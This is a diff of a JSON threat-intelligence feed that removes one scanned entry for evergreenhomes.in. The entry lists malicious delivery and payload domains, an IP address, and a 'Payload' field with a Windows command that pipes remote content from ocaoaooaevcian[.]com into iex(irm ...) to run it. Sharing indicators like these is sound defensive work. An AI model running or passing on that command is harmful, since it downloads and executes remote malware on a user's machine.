@@ -1310,31 +1310,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxed1c1h055q0omll511xmk2",
     "ScannedAt": "2026-12-08T07:10:50.754000+00:00"
-  },
-  {
-    "UrlDomain": "evergreenhomes.in",
-    "DeliveryUrl": [
-      "worktogetherr.com"
-    ],
-    "PayloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "103.211.216.53"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://worktogetherr.com/OT",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmxecj0oq05270omlf0iwnv9x",
-    "ScannedAt": "2026-12-08T06:56:35.988000+00:00"
   }
 ]
